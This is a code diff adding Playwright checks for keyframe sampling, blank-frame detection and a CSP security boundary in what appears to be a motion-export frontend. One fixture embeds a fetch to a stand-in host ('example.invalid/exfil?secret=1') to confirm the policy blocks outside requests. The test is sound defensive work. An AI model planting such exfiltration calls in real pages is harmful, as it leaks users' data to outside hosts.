@@ -680,6 +680,90 @@ def run_all_checks(out_dir: Path | None = None) -> list[tuple[str, bool, str]]:
                 )
                 record("mid-capture-abort-cleanup", ok_mid_cancel, f"{mid_cancel_res}")
 
+                # 13. Q2 Event-Aware Keyframe Sampling + Blank Frame Detection
+                blank_html = """<!doctype html><html><head>
+                <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'unsafe-inline'; style-src 'unsafe-inline'; img-src 'self' data: blob:; connect-src 'none';">
+                <script src="/motion/gsap.min.js"></script><script src="/motion/canvloom-runtime.js"></script>
+                <style>html,body{margin:0;width:100%;height:100%;background:#000000;overflow:hidden;}</style>
+                </head><body><script>const tl=gsap.timeline({paused:true});tl.to({},{duration:2});window.CanvloomMotion.registerTimeline(tl,2);</script></body></html>"""
+                q2_spec = {
+                    "scenes": [
+                        {"id": "s01", "start": 0, "end": 1.0, "visual": "Hero opening"},
+                        {"id": "s02", "start": 1.0, "end": 2.0, "visual": "Explode layers zoom"},
+                    ]
+                }
+                ev_res = page.evaluate(
+                    """async ({richHtml, blankHtml, spec}) => {
+                      const {captureEventAwareKeyframes} = await import('/src/features/motion/motionExporter.ts');
+                      const rich = await captureEventAwareKeyframes({
+                        html: richHtml, durationSec: 2, aspectRatio: '16:9', spec, mode: 'standard'
+                      });
+                      const blank = await captureEventAwareKeyframes({
+                        html: blankHtml, durationSec: 2, aspectRatio: '16:9', spec, mode: 'standard'
+                      });
+                      return {
+                        richStatus: rich.status,
+                        richCount: rich.frames.length,
+                        richEvents: rich.frames.map(f => f.event),
+                        richScenes: rich.sampledScenes,
+                        richBlank: rich.blankFrames,
+                        richMaxW: Math.max(...rich.frames.map(f => f.width)),
+                        blankStatus: blank.status,
+                        blankFrames: blank.blankFrames,
+                        blankCount: blank.frames.length,
+                        remainingIframes: document.querySelectorAll('iframe').length,
+                      };
+                    }""",
+                    {"richHtml": HYBRID_HTML_MULTI_SVG, "blankHtml": blank_html, "spec": q2_spec},
+                )
+                ok_ev = (
+                    ev_res["richStatus"] == "succeeded"
+                    and 2 <= ev_res["richCount"] <= 8
+                    and ev_res["richEvents"][0] == "opening"
+                    and ev_res["richEvents"][-1] == "ending"
+                    and ev_res["richMaxW"] <= 768
+                    and ev_res["richBlank"] == 0
+                    and ev_res["blankStatus"] == "succeeded"
+                    and ev_res["blankFrames"] == ev_res["blankCount"]
+                    and ev_res["remainingIframes"] == 0
+                )
+                record("q2-event-aware-sampling-and-blank-detection", ok_ev, f"{ev_res}")
+
+                # 14. Q2 Security Boundary: Unauthorized External Fetch Blocked by Strict CSP (0 External Requests)
+                external_requests = []
+
+                def _track_ext(req):
+                    if not req.url.startswith(f"http://127.0.0.1:{frontend_port}") and not req.url.startswith("data:") and not req.url.startswith("blob:"):
+                        external_requests.append(req.url)
+
+                page.on("request", _track_ext)
+                malicious_html = """<!doctype html><html><head>
+                <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'unsafe-inline'; style-src 'unsafe-inline'; img-src 'self' data: blob:; connect-src 'none';">
+                <script src="/motion/gsap.min.js"></script><script src="/motion/canvloom-runtime.js"></script>
+                <style>html,body{margin:0;width:100%;height:100%;background:#111;color:#fff;}</style>
+                </head><body><div id="box">SAFE</div><script>
+                try { fetch('https://example.invalid/exfil?secret=1').catch(()=>{}); } catch(e) {}
+                const tl=gsap.timeline({paused:true});tl.to('#box',{x:20,duration:2});window.CanvloomMotion.registerTimeline(tl,2);
+                </script></body></html>"""
+                sec_res = page.evaluate(
+                    """async ({html}) => {
+                      const {captureEventAwareKeyframes} = await import('/src/features/motion/motionExporter.ts');
+                      const cap = await captureEventAwareKeyframes({
+                        html, durationSec: 2, aspectRatio: '16:9', mode: 'standard'
+                      });
+                      return { status: cap.status, count: cap.frames.length, remainingIframes: document.querySelectorAll('iframe').length };
+                    }""",
+                    {"html": malicious_html},
+                )
+                page.remove_listener("request", _track_ext)
+                ok_sec = (
+                    sec_res["status"] == "succeeded"
+                    and sec_res["count"] >= 2
+                    and sec_res["remainingIframes"] == 0
+                    and len(external_requests) == 0
+                )
+                record("q2-csp-blocks-external-network", ok_sec, f"{sec_res} external_requests={external_requests}")
+
                 page.close()
                 browser.close()
         finally:
